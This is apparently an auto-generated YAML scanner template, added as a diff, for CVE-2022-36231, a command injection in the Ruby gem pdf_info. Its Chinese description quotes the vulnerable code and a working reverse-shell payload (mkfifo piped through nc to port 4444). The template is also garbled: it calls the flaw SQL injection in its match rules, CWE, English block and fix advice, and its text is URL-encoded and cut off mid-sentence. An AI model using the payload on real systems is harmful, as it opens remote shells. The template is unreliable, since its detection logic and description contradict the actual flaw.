@@ -1,0 +1,135 @@
+Id:
+VulnIde: 'vuln-Tss-5528'
+Name: 'pdf_info 命令注入漏洞(CVE-2022-36231)'
+CVEId: 'CVE-2022-36231'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/gems/pdf_info）'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/gems/pdf_info'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】pdf_info 命令注入漏洞(CVE-2022-36231)
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2022-36231%3C/p%3E
+  %3Cp%3Eruby gem [pdf_info]（https://rubygems.org/gems/pdf_info）<= 0.5.3在对“PDF：：Info”对象执行方法时容易受到OS命令注入的攻击。%3C/p%3E
+  %3Cp%3E使用特制有效负载的攻击者可以通过使用命令链执行OS命令。%3C/p%3E
+  %3Cp%3E##漏洞分析%3C/p%3E
+  %3Cp%3E创建新的“PDF：：Info”对象时，将调用“initialize”命令%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edef initialize(pdf_path)
+   @pdf_path = pdf_path
+  end
+  %3C/pre%3E
+  %3Cp%3E在对象初始化期间，不执行验证，而是使用用户提供的路径。%3C/p%3E
+  %3Cp%3E我们可以创建一个PDF：：Info对象，并使用以下内容返回PDF的元数据。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/env ruby
+  require 'pdf/info'
+  info = PDF::Info.new("./pdf/sample1.pdf")
+  pp info.metadata
+  %3C/pre%3E
+  %3Cp%3E当我们在“PDF：：Info”对象上调用“元数据”方法时，会调用“Process_put”方法，传递的参数是“命令”方法。%3C/p%3E
+  %3Cp%3E'命令'方法利用'@pdf_info '类变量在系统上执行'命令，并使用以下代码片段返回命令的输出。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eoutput = `#{self.class.command_path} -enc UTF-8 -f 1 -l -1 "#{@pdf_path}" 2> /dev/null`
+  %3C/pre%3E
+  %3Cp%3E与“initialize”方法一样，不会对“@pdf_PATH”变量执行验证。这允许我们使用带有''的命令链接来执行任意命令。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Einfo = PDF::Info.new('pdf/sample1.pdf; $(rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 127.0.0.1 4444>/tmp/f)')
+  pp info.metadata
+  %3C/pre%3E
+  %3Cp%3E上面的代码片段将在端口“4444”
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9536）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109536
+  https://github.com/affix/CVE-2022-36231
+  https://github.com/affix/CVE-2022-36231/raw/main/img/shell.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: pdf_info 命令注入漏洞(CVE-2022-36231)
+    Description: |
+      【语料描述】pdf_info 命令注入漏洞(CVE-2022-36231)
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2022-36231%3C/p%3E
+      %3Cp%3Eruby gem [pdf_info]（https://rubygems.org/gems/pdf_info）<= 0.5.3在对“PDF：：Info”对象执行方法时容易受到OS命令注入的攻击。%3C/p%3E
+      %3Cp%3E使用特制有效负载的攻击者可以通过使用命令链执行OS命令。%3C/p%3E
+      %3Cp%3E##漏洞分析%3C/p%3E
+      %3Cp%3E创建新的“PDF：：Info”对象时，将调用“initialize”命令%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edef initialize(pdf_path)
+       @pdf_path = pdf_path
+      end
+      %3C/pre%3E
+      %3Cp%3E在对象初始化期间，不执行验证，而是使用用户提供的路径。%3C/p%3E
+      %3Cp%3E我们可以创建一个PDF：：Info对象，并使用以下内容返回PDF的元数据。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/env ruby
+      require 'pdf/info'
+      info = PDF::Info.new("./pdf/sample1.pdf")
+      pp info.metadata
+      %3C/pre%3E
+      %3Cp%3E当我们在“PDF：：Info”对象上调用“元数据”方法时，会调用“Process_put”方法，传递的参数是“命令”方法。%3C/p%3E
+      %3Cp%3E'命令'方法利用'@pdf_info '类变量在系统上执行'命令，并使用以下代码片段返回命令的输出。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eoutput = `#{self.class.command_path} -enc UTF-8 -f 1 -l -1 "#{@pdf_path}" 2> /dev/null`
+      %3C/pre%3E
+      %3Cp%3E与“initialize”方法一样，不会对“@pdf_PATH”变量执行验证。这允许我们使用带有''的命令链接来执行任意命令。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Einfo = PDF::Info.new('pdf/sample1.pdf; $(rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 127.0.0.1 4444>/tmp/f)')
+      pp info.metadata
+      %3C/pre%3E
+      %3Cp%3E上面的代码片段将在端口“4444”
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9536）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9536)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9536). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
